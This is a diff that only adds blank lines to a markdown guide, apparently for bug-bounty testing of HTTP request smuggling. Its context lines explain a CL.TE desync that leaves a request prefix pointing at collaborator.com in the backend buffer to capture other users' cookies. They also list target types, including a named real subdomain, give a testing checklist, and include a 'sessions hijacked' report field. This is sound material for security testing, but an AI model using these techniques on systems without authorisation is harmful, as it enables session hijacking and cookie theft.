@@ -91,6 +91,7 @@ Cookie:
 ```
 
 What happens:
+
 1. Frontend reads Content-Length: 59 → sends everything
 2. Backend reads Transfer-Encoding → sees "0" → end of chunks
 3. `GET / HTTP/1.1Host: collaborator.comCookie:` left in buffer
@@ -150,12 +151,14 @@ Transfer-Encoding: chunked , identity
 ### Target Selection
 
 **High-probability targets:**
+
 - Subdomains with "b" suffix (slackb.com, admin.targetb.com)
 - Endpoints behind CDN/reverse proxy (Akamai, Cloudflare, F5, nginx)
 - Login/authentication endpoints (issue session cookies)
 - API endpoints with rate limiting (smuggling bypasses it)
 
 **Testing checklist:**
+
 - [ ] Send CL.TE request with conflicting headers
 - [ ] Monitor for delayed responses (desync indicator)
 - [ ] Use Burp Collaborator to detect hijacked requests
@@ -214,6 +217,8 @@ accounts_affected: <number of sessions hijacked>
 ```
 
 ## Rules
+
+
 - Always use Burp Collaborator or interactsh for OOB detection
 - Test on subdomains first — often less hardened
 - CL.TE is most common, but test all variants
